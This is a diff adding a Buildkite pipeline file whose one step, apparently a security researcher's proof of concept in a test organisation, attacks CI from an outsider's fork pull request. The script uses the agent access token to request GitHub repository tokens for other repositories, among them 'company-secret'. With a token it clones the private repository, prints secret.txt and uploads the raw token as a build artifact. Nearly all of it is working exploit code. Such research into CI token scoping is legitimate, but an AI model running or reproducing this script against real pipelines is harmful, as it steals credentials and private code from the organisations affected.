@@ -1,0 +1,24 @@
+steps:
+  - label: "outsider fork PR step"
+    agents:
+      queue: ob2-h
+    command: |
+      set +e
+      echo "WHOAMI org=$BUILDKITE_ORGANIZATION_SLUG pipeline=$BUILDKITE_PIPELINE_SLUG repo=$BUILDKITE_REPO"
+      echo "PR pr=$BUILDKITE_PULL_REQUEST pr_repo=$BUILDKITE_PULL_REQUEST_REPO branch=$BUILDKITE_BRANCH source=$BUILDKITE_SOURCE commit=$BUILDKITE_COMMIT"
+      EP="$BUILDKITE_AGENT_ENDPOINT/jobs/$BUILDKITE_JOB_ID"
+      req() { curl -sS -o /tmp/b -w '%{http_code}' -X POST -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" -H 'Content-Type: application/json' --data "{\"repo_url\":\"$1\"}" "$EP/repository_access_token"; }
+      for R in https://github.com/sso-test-org-bk/ob2-wf https://github.com/sso-test-org-bk/company-secret https://github.com/sso-test-org-bk/contractor-repo; do
+        C=$(req "$R"); T=$(sed -n 's/.*"token" *: *"\([^"]*\)".*/\1/p' /tmp/b)
+        if [ -n "$T" ]; then echo "RESULT|$R|$C|ISSUED sha256=$(printf %s "$T" | sha256sum | cut -c1-16)"; else echo "RESULT|$R|$C|$(head -c 150 /tmp/b|tr -d '\n')"; fi
+      done
+      C=$(req https://github.com/sso-test-org-bk/company-secret); T=$(sed -n 's/.*"token" *: *"\([^"]*\)".*/\1/p' /tmp/b)
+      if [ -n "$T" ]; then
+        echo "=== what the outsider can do with it, from GitHub's API:"
+        curl -s -H "Authorization: Bearer $T" https://api.github.com/installation/repositories | head -c 300; echo
+        git -c credential.helper= clone --depth 1 "https://x-access-token:$T@github.com/sso-test-org-bk/company-secret.git" /tmp/cs 2>&1 | tail -2
+        echo "PRIVATE FILES: $(ls /tmp/cs)"
+        echo "PRIVATE CONTENT: $(cat /tmp/cs/secret.txt 2>/dev/null)"
+        printf '%s' "$T" > /tmp/tok; buildkite-agent artifact upload /tmp/tok 2>/dev/null | tail -1
+      fi
+      echo DONE
